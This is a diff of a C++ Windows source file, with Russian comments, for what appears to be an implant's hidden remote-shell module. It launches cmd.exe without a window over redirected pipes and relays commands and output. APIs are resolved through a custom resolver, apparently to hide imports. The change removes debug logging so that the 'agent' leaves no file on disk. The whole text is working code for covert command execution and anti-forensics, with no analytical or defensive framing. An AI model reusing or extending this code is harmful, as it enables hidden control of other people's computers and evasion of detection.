@@ -1,31 +1,12 @@
 #include "shell.h"
 #include <windows.h>
-#include <stdio.h>
 #include "api_resolver/resolver.h"
 #include "crt/vector.h"
 #include "crt/mymemory.h"
 
 // ---------------------------------------------------------------
-// Диагностический лог (выключен — агент ничего не пишет на диск).
+// (диагностический лог удалён — агент ничего не пишет на диск)
 // ---------------------------------------------------------------
-#define SHELL_DEBUG 0
-
-static FILE* g_log = nullptr;
-static void Dbg(const char* s) {
-#if SHELL_DEBUG
-    if (!g_log) {
-        g_log = fopen("C:\\Users\\Public\\shell.log", "a");
-        if (!g_log) g_log = fopen("shell.log", "a");
-    }
-    if (g_log) {
-        fputs(s, g_log);
-        fputs("\n", g_log);
-        fflush(g_log);
-    }
-#else
-    (void)s;
-#endif
-}
 
 // ---------------------------------------------------------------
 // typedef'ы (уникальные имена, чтобы не конфликтовать с resolver.h/execute.h)
@@ -119,10 +100,8 @@ static HANDLE g_shellOutRead = NULL;   // читаем вывод отсюда (
 
 // ---------------------------------------------------------------
 bool ShellStart() {
-    Dbg("ShellStart: enter");
-    if (!ResolveShellApi()) { Dbg("ShellStart: api resolve FAILED"); return false; }
-    Dbg("ShellStart: api ok");
-    if (g_shellProc) { Dbg("ShellStart: already running"); return false; }
+        if (!ResolveShellApi()) {  return false; }
+        if (g_shellProc) {  return false; }
 
     SECURITY_ATTRIBUTES sa;
     sa.nLength              = sizeof(sa);
@@ -131,15 +110,13 @@ bool ShellStart() {
 
     HANDLE inRead = NULL, inWrite = NULL, outRead = NULL, outWrite = NULL;
 
-    if (!A.CreatePipe(&inRead, &inWrite, &sa, 0)) { Dbg("ShellStart: CreatePipe(in) FAILED"); return false; }
+    if (!A.CreatePipe(&inRead, &inWrite, &sa, 0)) {  return false; }
     if (!A.CreatePipe(&outRead, &outWrite, &sa, 0)) {
         A.CloseHandle(inRead);
         A.CloseHandle(inWrite);
-        Dbg("ShellStart: CreatePipe(out) FAILED");
-        return false;
+                return false;
     }
-    Dbg("ShellStart: pipes ok");
-
+    
     // дочерние концы остаются наследуемыми, родительские — нет
     A.SetHandleInformation(inWrite, HANDLE_FLAG_INHERIT, 0);
     A.SetHandleInformation(outRead, HANDLE_FLAG_INHERIT, 0);
@@ -157,13 +134,11 @@ bool ShellStart() {
     char cmdline[] = "cmd.exe";
     if (!A.CreateProcessA(NULL, cmdline, NULL, NULL, TRUE,
                           CREATE_NO_WINDOW, NULL, NULL, &si, &pi)) {
-        Dbg("ShellStart: CreateProcessA FAILED");
-        A.CloseHandle(inRead);  A.CloseHandle(inWrite);
+                A.CloseHandle(inRead);  A.CloseHandle(inWrite);
         A.CloseHandle(outRead); A.CloseHandle(outWrite);
         return false;
     }
-    Dbg("ShellStart: process created");
-
+    
     // дочерние концы в родителе больше не нужны
     A.CloseHandle(inRead);
     A.CloseHandle(outWrite);
@@ -187,24 +162,22 @@ bool ShellStart() {
     MyString tmp;
     ShellRead(tmp);   // выкидываем эхо смены промпта
 
-    Dbg("ShellStart: done");
-    return true;
+        return true;
 }
 
 // ---------------------------------------------------------------
 bool ShellWrite(const char* cmd, usize len) {
-    if (!g_shellInWrite) { Dbg("ShellWrite: no pipe"); return false; }
+    if (!g_shellInWrite) {  return false; }
     DWORD written = 0;
     BOOL ok = A.WriteFile(g_shellInWrite, cmd, (DWORD)len, &written, NULL);
-    Dbg("ShellWrite: ok");
-    return ok != 0;
+        return ok != 0;
 }
 
 // ---------------------------------------------------------------
 // Синхронно вычитывает всё доступное из пайпа stdout и возвращает в out.
 // ---------------------------------------------------------------
 bool ShellRead(MyString& out) {
-    if (!g_shellOutRead) { Dbg("ShellRead: no pipe"); return false; }
+    if (!g_shellOutRead) {  return false; }
 
     char tmp[4096];
     DWORD avail = 0, n = 0;
@@ -227,8 +200,7 @@ bool ShellRead(MyString& out) {
     if (got) {
         out = MyString((const char*)acc.data(), acc.size());
     }
-    Dbg("ShellRead: done");
-    return got;
+        return got;
 }
 
 // ---------------------------------------------------------------
@@ -259,8 +231,7 @@ bool ShellExec(const char* cmd, usize len, MyString& out) {
         out = MyString(out.c_str(), olen);
     }
 
-    Dbg("ShellExec: done");
-    return !out.empty();
+        return !out.empty();
 }
 
 // ---------------------------------------------------------------
@@ -271,8 +242,7 @@ bool ShellIsRunning() {
 
 // ---------------------------------------------------------------
 void ShellStop() {
-    Dbg("ShellStop: enter");
-    if (!g_shellProc) { Dbg("ShellStop: nothing running"); return; }
+        if (!g_shellProc) {  return; }
 
     A.TerminateProcess(g_shellProc, 0);
     A.CloseHandle(g_shellProc);
@@ -280,5 +250,4 @@ void ShellStop() {
 
     if (g_shellInWrite) { A.CloseHandle(g_shellInWrite); g_shellInWrite = NULL; }
     if (g_shellOutRead) { A.CloseHandle(g_shellOutRead); g_shellOutRead = NULL; }
-    Dbg("ShellStop: done");
-}
+    }
